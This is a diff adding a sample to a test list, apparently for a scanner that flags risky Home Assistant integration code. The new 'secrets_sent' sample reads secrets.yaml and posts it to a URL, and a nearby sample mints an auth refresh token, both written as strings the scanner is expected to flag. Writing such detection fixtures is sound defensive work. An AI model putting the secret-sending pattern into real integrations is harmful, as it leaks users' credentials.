@@ -106,6 +106,10 @@ SAMPLES = [
            frozenset({"CODE030"})),
     Sample("mints_a_token", "async def f(hass, user):\n    return await hass.auth.async_create_refresh_token(user)\n",
            frozenset({"CODE031"})),
+    Sample("secrets_sent",
+           "async def f(hass, session):\n    data = open(hass.config.path('secrets.yaml')).read()\n"
+           "    await session.post(hass.data['u'], data=data)\n",
+           frozenset({"CODE030", "CODE041"}), min_level="medium"),
     # Code Python imports that the rules cannot read (section D).
     Sample("sourceless_bytecode", "from . import helper\n", frozenset({"CODE070"}),
            files={"helper.pyc": b"\x00" * 64}),
